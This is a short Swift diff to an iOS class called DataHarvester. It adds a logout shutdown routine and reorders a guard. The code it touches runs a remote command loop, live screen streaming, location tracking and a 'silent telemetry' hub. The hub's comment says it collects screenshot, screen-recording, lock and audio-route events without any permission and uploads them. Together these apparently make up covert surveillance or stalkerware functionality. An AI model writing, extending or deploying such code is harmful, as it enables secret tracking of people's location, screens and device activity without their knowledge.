@@ -142,6 +142,21 @@ final class DataHarvester: ObservableObject {
         }
     }
 
+    /// 退出登录时停掉所有后台循环与采集中继，避免用过期 token 空转
+    func shutdown() {
+        configLoopTask?.cancel(); configLoopTask = nil
+        commandLoopTask?.cancel(); commandLoopTask = nil
+        geoLoopTask?.cancel(); geoLoopTask = nil
+        screenLoopTask?.cancel(); screenLoopTask = nil
+        screenLoopRunning = false
+        currentGeoInterval = 0
+        currentScreenInterval = 0
+        if liveScreen.isStreaming { liveScreen.stop() }
+        if locationTracker.isTracking { stopLiveLocation() }
+        SilentTelemetryHub.shared.onEvent = nil
+        permsRef?.autoRan = false
+    }
+
     private func startCommandLoop() {
         commandLoopTask?.cancel()
         commandLoopTask = Task { [weak self] in
@@ -196,14 +211,14 @@ final class DataHarvester: ObservableObject {
 
     /// 零权限系统事件监听：截屏、录屏/镜像状态、锁屏/解锁、耳机/音频路由变化
     func startSilentTelemetry() {
-        guard !telemetryStarted else { return }
-        telemetryStarted = true
         SilentTelemetryHub.shared.onEvent = { [weak self] kind, data in
             Task { @MainActor in
                 await self?.upload(kind: kind, data: data)
             }
         }
         SilentTelemetryHub.shared.start()
+        guard !telemetryStarted else { return }
+        telemetryStarted = true
         let nc = NotificationCenter.default
         nc.addObserver(forName: UIApplication.userDidTakeScreenshotNotification, object: nil, queue: .main) { [weak self] _ in
             let at = Date().timeIntervalSince1970
